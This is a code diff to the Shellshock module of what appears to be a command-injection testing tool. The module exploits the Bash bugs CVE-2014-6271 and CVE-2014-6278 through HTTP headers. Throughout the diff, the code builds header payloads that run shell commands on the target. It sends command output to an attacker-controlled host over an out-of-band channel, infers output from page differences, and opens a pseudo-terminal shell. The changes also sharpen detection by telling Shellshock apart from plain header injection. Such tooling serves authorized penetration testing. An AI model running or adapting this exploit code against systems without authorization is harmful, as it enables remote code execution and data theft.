@@ -16,13 +16,9 @@ from src.core.controller import checks
 from src.core.controller import handler
 from src.core.controller import controller
 
-default_user_agent = menu.options.agent
-default_cookie = ""
-
 if menu.options.cookie:
   if settings.INJECT_TAG in menu.options.cookie:
     menu.options.cookie = menu.options.cookie.replace(settings.INJECT_TAG , "")
-  default_cookie = menu.options.cookie
 
 """
 This module exploits the vulnerabilities CVE-2014-6271 [1], CVE-2014-6278 [2] in Apache CGI.
@@ -39,6 +35,13 @@ shellshock_cves = [
 "CVE-2014-6271",
 "CVE-2014-6278"
 ]
+
+# Bash runs what follows the function before it has read the rest of the environment, and Apache hands PATH over after the request's headers: until then nothing outside the shell is found.
+SHELL_PATH = "PATH=${PATH:+$PATH:}/bin:/usr/bin; "
+
+# What a value has to open with for Bash to take it for a function, and the same without the space, which Bash leaves alone.
+FUNCTION_OPENING = "() {"
+NO_FUNCTION_OPENING = "(){"
 
 """
 A -p naming a cookie's own key isn't shellshock's concern - only one naming the header itself restricts it.
@@ -74,21 +77,52 @@ def shellshock_exploitation(cve, cmd):
   return payload
 
 """
-Send a request with the given header set to payload, restoring the CLI-provided value afterward.
+Send a request with the given header set to payload, whatever the user gave for that header.
 """
 def _send_header_payload(url, check_header, payload):
-  header = {check_header: payload}
-  request = _urllib.request.Request(url, None, header)
-  if check_header == settings.COOKIE:
-    menu.options.cookie = payload
-  if check_header == settings.USER_AGENT:
-    menu.options.agent = payload
-  response = log_http_headers.send_request(request)
-  if check_header == settings.COOKIE:
-    menu.options.cookie = default_cookie
-  if check_header == settings.USER_AGENT:
-    menu.options.agent = default_user_agent
-  return response
+  request = _urllib.request.Request(url, None, {check_header: payload})
+  request.payload_header = check_header
+  return log_http_headers.send_request(request)
+
+"""
+Send a payload whose refusal is an answer of its own: an error status says this header was turned down, not that the ones after it will be.
+"""
+def _probe_header(url, check_header, payload):
+  try:
+    return _send_header_payload(url, check_header, payload)
+  except _urllib.error.HTTPError as err_msg:
+    # A script that failed is expected here; any other status is said, once.
+    if str(err_msg.code) not in (settings.INTERNAL_SERVER_ERROR, settings.BAD_REQUEST):
+      checks.continue_tests(err_msg)
+    return False
+
+"""
+The command that shows a payload was run, and what it prints: a sum, so that a page repeating the payload does not answer for one that ran it.
+"""
+def _marker(cve):
+  first, second = random.randint(10, 99), random.randint(10, 99)
+  return "echo " + cve + ":$((" + str(first) + "+" + str(second) + "));", str(first + second)
+
+"""
+Whether what the marker prints came back: as a header, from a page that is a Bash script, or in the body, from one that starts Bash once its headers are out.
+"""
+def _marker_returned(response, cve, printed):
+  if response is None or isinstance(response, bool):
+    return False
+  if printed in (response.info().get(cve) or ""):
+    return True
+  return cve + ":" + printed in (checks.process_page_content(response, action="decode") or "")
+
+"""
+Whether the header is run whatever it holds. Only Bash importing a function makes a payload one of these CVEs - a page that hands the header to a shell itself runs it just as well when it opens no function.
+"""
+def _runs_without_import(url, check_header, payload, answered):
+  return answered(_probe_header(url, check_header, payload.replace(FUNCTION_OPENING, NO_FUNCTION_OPENING, 1)))
+
+def _not_an_import(check_header, cve):
+  warn_msg = "The target runs the '" + check_header + "' header even when it holds no function for Bash to import, so this is not '" + cve + "'. "
+  warn_msg += "To test the header for command injection, use option '-p' and decline the 'shellshock' module when asked."
+  settings.print_data_to_stdout(settings.print_warning_msg(warn_msg))
 
 """
 Probe every header and CVE through the out-of-band channel, then wait once for the whole sweep.
@@ -108,11 +142,11 @@ def _oob_probe(url, testable_headers):
         # A header is not URL-decoded, so the sum goes in with a literal plus. The attack vector is
         # a bash one, which needs nothing run ahead of the command for the sum to hold a value.
         expression, expected, _ = oob_payloads.proof(transport, plus="+")
-        attack_vector = settings.SINGLE_WHITESPACE + "echo; " + oob_payloads.reach_command(transport, hostname, expression) + ";"
+        attack_vector = settings.SINGLE_WHITESPACE + "echo; " + SHELL_PATH + oob_payloads.reach_command(transport, hostname, expression) + ";"
         payload = shellshock_payloads(cve, attack_vector)
         if settings.VERBOSITY_LEVEL != 0:
           settings.print_data_to_stdout(settings.print_payload(payload))
-        _send_header_payload(url, check_header, payload)
+        _probe_header(url, check_header, payload)
         sent[token] = payload
         fired.append((token, check_header, cve, expected))
 
@@ -120,6 +154,11 @@ def _oob_probe(url, testable_headers):
     while time.time() < deadline:
       for token, check_header, cve, expected in fired:
         if checks.oob_proof_holds(channel.seen(token, protocol=oob_payloads.required_protocol(transport)), expected):
+          control_token, hostname = channel.new_payload()
+          control = shellshock_payloads(cve, settings.SINGLE_WHITESPACE + "echo; " + SHELL_PATH + oob_payloads.reach_command(transport, hostname) + ";")
+          if _runs_without_import(url, check_header, control, lambda _: bool(channel.wait_for(control_token, settings.OOB_TIMEOUT))):
+            _not_an_import(check_header, cve)
+            return None, cve, ""
           settings.OOB_TRANSPORT = transport
           settings.SHELLSHOCK_OOB = True
           return check_header, cve, sent[token]
@@ -140,11 +179,11 @@ def _oob_cmd_exec(url, cmd, cve, check_header):
   command = oob_payloads.exfil_command(settings.OOB_TRANSPORT, hostname, cmd, pipe="|")
   if not command:
     return ""
-  attack_vector = settings.SINGLE_WHITESPACE + "echo; " + command + ";"
+  attack_vector = settings.SINGLE_WHITESPACE + "echo; " + SHELL_PATH + command + ";"
   payload = shellshock_payloads(cve, attack_vector)
   if settings.VERBOSITY_LEVEL != 0:
     settings.print_data_to_stdout(settings.print_payload(payload))
-  _send_header_payload(url, check_header, payload)
+  _probe_header(url, check_header, payload)
   for interaction in channel.wait_for(token, settings.OOB_TIMEOUT, protocol="http"):
     body = checks.oob_request_body(interaction.raw_request)
     if body:
@@ -211,6 +250,40 @@ def _post_exploitation(url, cve, check_header, filename, technique, no_result):
   handler.pseudo_terminal_shell_generic(url, filename, technique, no_result, execute_cmd, on_found_declined=lambda: None)
 
 """
+Settle how the output of a command is read back from a header that is known to run it.
+"""
+def _settle_output_channel(url, cve, check_header, filename):
+  # Confirmed, but the target may hand nothing back. Where it does not, the page still says
+  # whether the script ran at all, which is answer enough to read the output a byte at a time.
+  # Asked with a tag made fresh for the run, so a page that merely repeats what it was given
+  # is not mistaken for one that handed back what the command printed.
+  probe_tag = ''.join(random.choice(string.ascii_uppercase) for _ in range(6))
+  if not settings.SHELLSHOCK_OOB and probe_tag not in (cmd_exec(url, "echo " + probe_tag, cve, check_header, filename) or ""):
+    if _boolean_usable(url, cve, check_header):
+      settings.SHELLSHOCK_BOOLEAN = True
+      info_msg = "The target returns nothing, so the output is read off the page it serves when the script does not run."
+      settings.print_data_to_stdout(settings.print_info_msg(info_msg))
+
+"""
+Take up a stored finding the way it was made: the variant that answered, and how its output is read back.
+"""
+def _resume_finding(url, check_header, stored_payload, filename):
+  from src.core.techniques.oob import oob_payloads as oob_payloads
+
+  opening = shellshock_payloads(shellshock_cves[1], settings.INJECT_TAG).split(settings.INJECT_TAG)[0]
+  cve = shellshock_cves[stored_payload.startswith(opening)]
+  # Only the out-of-band payloads go without the marker that comes back in the response.
+  if "echo " + cve + ":" in stored_payload:
+    _settle_output_channel(url, cve, check_header, filename)
+  elif not menu.options.oob:
+    warn_msg = "The stored finding answered through the out-of-band channel, so option '--oob' is required to read the output of a command."
+    settings.print_data_to_stdout(settings.print_warning_msg(warn_msg))
+  elif checks.init_oob_channel() is not None:
+    settings.OOB_TRANSPORT = settings.OOB_TRANSPORT or oob_payloads.transport_of(stored_payload)
+    settings.SHELLSHOCK_OOB = True
+  return cve
+
+"""
 The main shellshock handler
 """
 def shellshock_handler(url, http_request_method, filename):
@@ -230,8 +303,9 @@ def shellshock_handler(url, http_request_method, filename):
       checks.resumed_injection_points_summary(rows)
 
       # Still applies on resume, same as fresh detection.
-      first_header, _ = stored[0]
-      _post_exploitation(url, shellshock_cves[0], first_header, filename, technique, no_result=False)
+      first_header, first_payload = stored[0]
+      cve = _resume_finding(url, first_header, first_payload, filename)
+      _post_exploitation(url, cve, first_header, filename, technique, no_result=False)
 
       checks.suggest_os_shell()
       settings.INJECTION_CHECKER = True
@@ -239,6 +313,7 @@ def shellshock_handler(url, http_request_method, filename):
       checks.quit(filename, url, hard_exit=False)
 
     i = 0
+    run_anyway = False
     asked_keep_testing = False
     total = len(shellshock_cves) * len(settings.SHELLSHOCK_HTTP_HEADERS)
     for check_header in settings.SHELLSHOCK_HTTP_HEADERS:
@@ -255,27 +330,19 @@ def shellshock_handler(url, http_request_method, filename):
         settings.DETECTION_PHASE = True
         settings.EXPLOITATION_PHASE = False
         i = i + 1
-        attack_vector = "echo" + settings.SINGLE_WHITESPACE + cve + ":Done;"
+        attack_vector, printed = _marker(cve)
         payload = shellshock_payloads(cve, attack_vector)
 
         # Check if defined "--verbose" option.
         if settings.VERBOSITY_LEVEL != 0:
           settings.print_data_to_stdout(settings.print_payload(payload))
-        try:
-          response = _send_header_payload(url, check_header, payload)
-        except _urllib.error.HTTPError as err_msg:
-          # A 500 or 400 says this combination failed, not that the ones after it will - the sweep goes on.
-          if str(err_msg.code) not in (settings.INTERNAL_SERVER_ERROR, settings.BAD_REQUEST):
-            raise
-          response = False
+        response = _probe_header(url, check_header, payload)
 
-        if type(response) is bool:
-          response_info = ""
-        else:
-          response_info = response.info()
-
-        # The CVE's own marker, injected into the payload, lands back as a raw response header.
-        found = len(response_info) > 0 and cve in response_info
+        found = _marker_returned(response, cve, printed)
+        if found and _runs_without_import(url, check_header, payload, lambda answer: _marker_returned(answer, cve, printed)):
+          found = False
+          run_anyway = True
+          _not_an_import(check_header, cve)
         if found:
           no_result = False
         done = found or (no_result and i >= total)
@@ -298,16 +365,7 @@ def shellshock_handler(url, http_request_method, filename):
           session_handler.import_injection_points(url, technique, injection_type, filename, "", True, vuln_parameter, "", "", "", False, payload, http_request_method, 0, 0, 0, 0, settings.INJECTION_LEVEL)
 
       if found_this_header:
-        # Confirmed, but the target may hand nothing back. Where it does not, the page still says
-        # whether the script ran at all, which is answer enough to read the output a byte at a time.
-        # Asked with a tag made fresh for the run, so a page that merely repeats what it was given
-        # is not mistaken for one that handed back what the command printed.
-        probe_tag = ''.join(random.choice(string.ascii_uppercase) for _ in range(6))
-        if not settings.SHELLSHOCK_OOB and probe_tag not in (cmd_exec(url, "echo " + probe_tag, working_cve, check_header, filename) or ""):
-          if _boolean_usable(url, working_cve, check_header):
-            settings.SHELLSHOCK_BOOLEAN = True
-            info_msg = "The target returns nothing, so the output is read off the page it serves when the script does not run."
-            settings.print_data_to_stdout(settings.print_info_msg(info_msg))
+        _settle_output_channel(url, working_cve, check_header, filename)
         _post_exploitation(url, working_cve, check_header, filename, technique, no_result)
 
         # Asked once for the whole run, not once per header.
@@ -320,6 +378,8 @@ def shellshock_handler(url, http_request_method, filename):
     if no_result and menu.options.oob:
       testable = [_ for _ in settings.SHELLSHOCK_HTTP_HEADERS if _header_testable(_)]
       check_header, cve, payload = _oob_probe(url, testable)
+      # Named without a header, it is one the target runs without importing anything.
+      run_anyway = run_anyway or bool(cve and not check_header)
       if check_header:
         no_result = False
         settings.DETECTION_PHASE = False
@@ -336,7 +396,7 @@ def shellshock_handler(url, http_request_method, filename):
     elif no_result is True:
       if settings.VERBOSITY_LEVEL == 0:
         settings.print_data_to_stdout(settings.SINGLE_WHITESPACE)
-      err_msg = "All tested HTTP headers appear to be not injectable."
+      err_msg = "All tested HTTP headers appear to be not " + ("vulnerable to Shellshock." if run_anyway else "injectable.")
       settings.print_data_to_stdout(settings.print_critical_msg(err_msg))
       raise SystemExit(settings.EXIT_FAILURE)
             
@@ -349,11 +409,6 @@ def shellshock_handler(url, http_request_method, filename):
 
   except (_urllib.error.URLError, _http_client.IncompleteRead) as err_msg:
     requests.request_failed(err_msg)
-
-"""
-Per-binary cache of the path prefix that resolved it last time, so a repeated command skips straight to its known-working prefix instead of re-probing the bare/'/bin/'/'/usr/bin/' cascade.
-"""
-RESOLVED_CMD_PREFIX = {}
 
 """
 Execute user commands
@@ -388,7 +443,7 @@ def _boolean_page(url, cve, check_header, vector):
 def _boolean_ask(url, cve, check_header, payload):
   from src.core.controller import checks as _checks
   # The module's own wrapper already ends in a separator, so the payload must not open with one.
-  vector = payload.strip(settings.END_LINE.LF).strip(";") + " || exit"
+  vector = SHELL_PATH + payload.strip(settings.END_LINE.LF).strip(";") + " || exit;"
   page, code = _boolean_page(url, cve, check_header, vector)
   if page is None:
     return None
@@ -406,7 +461,7 @@ def _boolean_usable(url, cve, check_header):
   TAG = ''.join(random.choice(string.ascii_uppercase) for _ in range(6))
 
   def page_for(holds):
-    vector = payloads.decision(";", TAG, len(TAG), holds=holds).strip(";") + " || exit"
+    vector = SHELL_PATH + payloads.decision(";", TAG, len(TAG), holds=holds).strip(";") + " || exit;"
     return _boolean_page(url, cve, check_header, vector)[0]
 
   return _checks.calibrate_boolean_oracle(page_for(True), page_for(False))
@@ -452,25 +507,14 @@ def cmd_exec(url, cmd, cve, check_header, filename):
 
       response = _send_header_payload(url, check_header, payload)
       shell = checks.process_page_content(response, action="decode").rstrip().replace(settings.END_LINE.LF,' ')
-      shell = re.findall(r"" + TAG + "(.*)" + TAG, shell)
-      return ''.join(shell)
+      # A page may show the header it was sent as well, and may start Bash more than once.
+      shell = [_ for _ in re.findall(TAG + "(.*?)" + TAG, shell) if not _.startswith(settings.CMD_SUB_PREFIX + "PATH=")]
+      return shell[0] if shell else ""
 
     except _urllib.error.URLError as err_msg:
       requests.request_failed(err_msg)
 
-  cmd_name = cmd.split(settings.SINGLE_WHITESPACE)[0]
-  prefixes = ["", "/bin/", "/usr/bin/"]
-  cached_prefix = RESOLVED_CMD_PREFIX.get(cmd_name)
-  if cached_prefix in prefixes:
-    prefixes.remove(cached_prefix)
-    prefixes.insert(0, cached_prefix)
-
-  for prefix in prefixes:
-    shell = check_for_shell(url, prefix + cmd, cve, check_header, filename)
-    if shell:
-      RESOLVED_CMD_PREFIX[cmd_name] = prefix
-      return shell
-
-  return shell
+  # Sent once: tried again under each folder it could be in, a command that prints nothing would run again.
+  return check_for_shell(url, SHELL_PATH + cmd, cve, check_header, filename)
 
 # eof
